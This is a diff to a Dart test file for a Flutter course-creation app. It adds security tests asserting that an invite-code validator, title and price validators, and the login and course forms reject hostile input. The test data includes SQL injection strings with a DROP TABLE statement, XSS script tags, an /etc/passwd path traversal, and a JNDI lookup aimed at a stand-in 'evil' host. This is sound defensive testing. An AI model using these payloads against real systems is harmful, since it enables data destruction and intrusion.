@@ -1,10 +1,15 @@
 import 'package:creator_course_studio/core/constants/app_constants.dart';
 import 'package:creator_course_studio/core/router/app_router.dart';
+import 'package:creator_course_studio/core/theme/app_theme.dart';
 import 'package:creator_course_studio/features/auth/domain/auth_repository.dart';
 import 'package:creator_course_studio/features/auth/domain/user_profile.dart';
 import 'package:creator_course_studio/features/auth/domain/user_role.dart';
 import 'package:creator_course_studio/features/auth/presentation/auth_providers.dart';
+import 'package:creator_course_studio/features/auth/presentation/login_screen.dart';
+import 'package:creator_course_studio/features/courses/domain/plan_quota_validator.dart';
+import 'package:creator_course_studio/features/courses/presentation/widgets/course_form_sheet.dart';
 import 'package:creator_course_studio/main.dart';
+import 'package:flutter/material.dart';
 import 'package:flutter_riverpod/flutter_riverpod.dart';
 import 'package:flutter_test/flutter_test.dart';
 
@@ -190,6 +195,138 @@ void main() {
           AppRoutes.suspended,
         );
       }
+    });
+  });
+
+  group('SQL Injection, XSS & Malformed Input Validation Security', () {
+    test('rejects SQLi, XSS, path traversal, and oversized invite codes', () {
+      const maliciousPayloads = [
+        "' OR 1=1 --",
+        "' OR '1'='1",
+        "PKAI26'; DROP TABLE courses;--",
+        '<script>alert(1)</script>',
+        '<img src=x onerror=alert(1)>',
+        '../../etc/passwd',
+        r'${jndi:ldap://evil}',
+      ];
+
+      for (final payload in maliciousPayloads) {
+        expect(
+          PlanQuotaValidator.validateInviteCode(payload),
+          isNotNull,
+          reason: 'Malicious invite payload must be rejected: $payload',
+        );
+      }
+
+      // Oversized 2,000-character buffer
+      expect(
+        PlanQuotaValidator.validateInviteCode('A' * 2000),
+        isNotNull,
+      );
+    });
+
+    test('rejects XSS script tags, oversized strings, and negative/injected PKR prices',
+        () {
+      expect(
+        PlanQuotaValidator.validateSafeTitle('<script>alert(1)</script>Figma'),
+        isNotNull,
+      );
+      expect(
+        PlanQuotaValidator.validateSafeTitle('<SCRIPT src="x"></SCRIPT>Course'),
+        isNotNull,
+      );
+      expect(
+        PlanQuotaValidator.validateSafeTitle('X' * 500),
+        isNotNull,
+      );
+
+      for (final badPrice in const [
+        '-1',
+        '-99999',
+        "100 OR 1=1",
+        '<script>1</script>',
+        '999999999',
+      ]) {
+        expect(
+          PlanQuotaValidator.validatePkrPrice(badPrice),
+          isNotNull,
+          reason: 'Invalid PKR price must be rejected: $badPrice',
+        );
+      }
+    });
+
+    testWidgets(
+        'LoginScreen and CourseFormSheet block SQLi/XSS & negative PKR form submissions cleanly',
+        (WidgetTester tester) async {
+      // 1. LoginScreen rejects SQLi non-email payload
+      await tester.pumpWidget(
+        ProviderScope(
+          overrides: [
+            authRepositoryProvider.overrideWithValue(_FixedRoleAuthRepo(null)),
+          ],
+          child: MaterialApp(
+            theme: AppTheme.lightTheme,
+            home: const LoginScreen(),
+          ),
+        ),
+      );
+      await tester.pumpAndSettle();
+
+      await tester.enterText(
+        find.widgetWithText(TextFormField, 'Email address'),
+        "' OR 1=1 --",
+      );
+      await tester.enterText(
+        find.widgetWithText(TextFormField, 'Password'),
+        '123',
+      );
+      await tester.ensureVisible(find.widgetWithText(ElevatedButton, 'Sign In'));
+      await tester.tap(find.widgetWithText(ElevatedButton, 'Sign In'));
+      await tester.pumpAndSettle();
+
+      expect(find.text('Enter a valid email address.'), findsOneWidget);
+      expect(
+        find.text('Password must be at least 6 characters.'),
+        findsOneWidget,
+      );
+
+      // 2. CourseFormSheet rejects XSS title and negative PKR price
+      await tester.pumpWidget(
+        ProviderScope(
+          overrides: [
+            authRepositoryProvider.overrideWithValue(
+              _FixedRoleAuthRepo(_profileFor(UserRole.creator)),
+            ),
+          ],
+          child: MaterialApp(
+            theme: AppTheme.darkTheme,
+            home: const Scaffold(body: CourseFormSheet()),
+          ),
+        ),
+      );
+      await tester.pumpAndSettle();
+
+      await tester.enterText(
+        find.widgetWithText(TextFormField, 'Course title'),
+        '<script>alert(1)</script>',
+      );
+      await tester.enterText(
+        find.widgetWithText(TextFormField, 'Description'),
+        'Valid description',
+      );
+      await tester.enterText(
+        find.widgetWithText(TextFormField, 'Price (PKR)'),
+        '-2500',
+      );
+      await tester.ensureVisible(
+        find.widgetWithText(ElevatedButton, 'Create Course'),
+      );
+      await tester.tap(find.widgetWithText(ElevatedButton, 'Create Course'));
+      await tester.pumpAndSettle();
+
+      expect(find.text('HTML script tags are not allowed.'), findsOneWidget);
+      expect(find.text('Enter 0 or a positive PKR amount.'), findsOneWidget);
+      expect(tester.takeException(), isNull);
     });
   });
 }
